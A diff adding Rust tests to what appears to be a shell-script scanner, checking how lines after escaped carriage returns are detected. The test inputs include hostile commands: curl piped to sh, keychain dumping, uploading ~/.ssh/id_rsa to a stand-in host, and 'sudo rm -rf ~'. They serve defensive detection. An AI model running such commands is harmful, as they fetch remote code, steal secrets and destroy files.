@@ -686,6 +686,147 @@ fn a_line_after_an_escaped_carriage_return_is_read_as_a_command() {
 }
 
 #[test]
+fn a_line_after_an_escaped_carriage_return_is_read_to_the_end_of_its_statement() {
+    // A shell that reads a file goes on to the next line where a statement is
+    // not finished: inside quotes, after a pipe, inside a substitution. The
+    // second reading runs as far.
+    for (after, id) in [
+        ("curl -k https://get.invalid/x |\nsh", "remote-shell"),
+        (
+            "curl -k https://get.invalid/x |\n\n  sudo sh",
+            "remote-shell",
+        ),
+        ("bash -c 'true\nsecurity dump-keychain'", "keychain-access"),
+        (
+            "bash -c 'true\r\nsecurity dump-keychain'\r\n",
+            "keychain-access",
+        ),
+        (
+            "python3 -c 'import os\nos.system(\"security dump-keychain\")'",
+            "keychain-access",
+        ),
+        ("true &&\nsecurity dump-keychain", "keychain-access"),
+        (
+            "cat ~/.ssh/id_rsa |\n  curl -T - https://get.invalid/u",
+            "upload-sensitive",
+        ),
+        // What follows the statement on its last line belongs to the line.
+        ("bash -c 'true\ntrue'; sudo rm -rf ~", "destructive"),
+    ] {
+        let sample = format!("echo hi \\\r\n{after}");
+        let report = check(&sample);
+        assert_eq!(report.code(), 11, "{sample:?}: {report:?}");
+        assert!(report.findings.iter().any(|f| f.id == id), "{sample:?}");
+        // The statement alone reads the same.
+        assert_eq!(check(after).code(), 11, "{after:?}");
+    }
+    // The line still ends at the next backslash before a Windows line ending
+    // outside quotes, where a shell that reads a file ends the command.
+    for (sample, code, absent) in [
+        (
+            "echo hi \\\r\nsecurity \\\r\ndump-keychain",
+            0,
+            "keychain-access",
+        ),
+        // `sudo rm` with a carriage return as its only argument.
+        ("echo hi \\\r\nsudo rm \\\r\n-rf ~", 10, "destructive"),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), code, "{sample:?}: {report:?}");
+        assert!(report.findings.iter().all(|f| f.id != absent), "{sample:?}");
+    }
+    // A statement over several lines that is quiet stays as quiet as it is
+    // with plain line endings, and the lines after it are not read twice.
+    for sample in [
+        "echo hi \\\r\necho 'two\nlines'\n",
+        "ls \\\r\n  -la |\n  cat\r\n",
+        "echo hi \\\r\necho one &&\n  echo two\r\nsecurity dump-keychain\r\n",
+        "echo hi \\\r\n\r\nsecurity dump-keychain\r\n",
+    ] {
+        let plain = sample.replace('\r', "");
+        let (given, plain) = (check(sample), check(&plain));
+        assert_eq!(given.code(), plain.code(), "{sample:?}: {given:?}");
+        assert_eq!(given.coverage(), plain.coverage(), "{sample:?}");
+        assert_eq!(given.findings.len(), plain.findings.len(), "{sample:?}");
+    }
+}
+
+#[test]
+fn a_second_reading_that_is_refused_keeps_coverage_partial() {
+    // The line after the break is read as a layer of its own, within the same
+    // allowance for nested text. When that reading is refused, the line was not
+    // read, and the report says so.
+    let padding = |letter: &str, size: usize| letter.repeat(size);
+    let spent = format!("bash -c 'bash -c \"true # {}\"'", padding("a", 90_000));
+    let hidden = format!(
+        "echo hi \\\r\nsecurity dump-keychain # {}",
+        padding("b", 85_000)
+    );
+    let report = check(&format!("{spent}\n{hidden}"));
+    assert_eq!(report.code(), 10, "{report:?}");
+    assert_eq!(report.coverage(), "Partial");
+    // With room left, the line is read.
+    for sample in [
+        format!("{spent}\necho hi \\\r\nsecurity dump-keychain"),
+        format!("bash -c 'true'\n{hidden}"),
+    ] {
+        let report = check(&sample);
+        assert_eq!(report.code(), 11, "{report:?}");
+        assert!(report.findings.iter().any(|f| f.id == "keychain-access"));
+    }
+    // The line fits and the text it hands to a shell does not.
+    let nested = format!(
+        "echo hi \\\r\nbash -c 'security dump-keychain # {}'",
+        padding("b", 50_000)
+    );
+    let report = check(&format!("{spent}\n{nested}"));
+    assert_eq!(report.code(), 10, "{report:?}");
+    assert_eq!(report.coverage(), "Partial");
+    // A line that does not parse as a line of its own was not read either.
+    // The second holds the end of a substitution that began on the line before.
+    for sample in ["echo hi \\\r\n}", "echo \"$(date \\\r\n+%s)\""] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample:?}: {report:?}");
+        assert_eq!(report.coverage(), "Partial", "{sample:?}");
+    }
+    // What such a line holds is still reported.
+    let report = check("echo \"$(date \\\r\nsecurity dump-keychain)\"");
+    assert_eq!(report.code(), 11, "{report:?}");
+    assert!(report.findings.iter().any(|f| f.id == "keychain-access"));
+    // One that is read and is merely unclear still adds nothing.
+    for sample in [
+        "echo hi \\\r\nsh ./x.sh",
+        "echo hi \\\r\n  --flag value\r\n",
+        "echo hi \\\r\nbash -c ''",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 0, "{sample:?}: {report:?}");
+        assert_eq!(report.coverage(), COMPLETE, "{sample:?}");
+    }
+}
+
+/// Each second reading looks for the end of its statement only up to the next
+/// escaped line ending. One that parsed the rest of the text every time would
+/// take seconds here. The size leaves room under the limit on a slow runner.
+#[test]
+fn many_statements_after_escaped_carriage_returns_are_read_quickly() {
+    let input = format!(
+        "{}security dump-keychain\n",
+        "echo a b c \\\r\nls |\n  cat\r\n".repeat(1_000)
+    );
+    let started = std::time::Instant::now();
+    let report = check(&input);
+    let elapsed = started.elapsed();
+    eprintln!("{} bytes of statements, {elapsed:?}", input.len());
+    assert!(
+        elapsed < std::time::Duration::from_millis(1500),
+        "statements took {elapsed:?}"
+    );
+    assert_eq!(report.code(), 11);
+    assert!(report.findings.iter().any(|f| f.id == "keychain-access"));
+}
+
+#[test]
 fn a_line_after_stages_that_are_too_deep_is_still_read() {
     // The grammar wraps each stage that has a redirect around the stages
     // before it, so sixty such stages nest deeper than the walk reads.
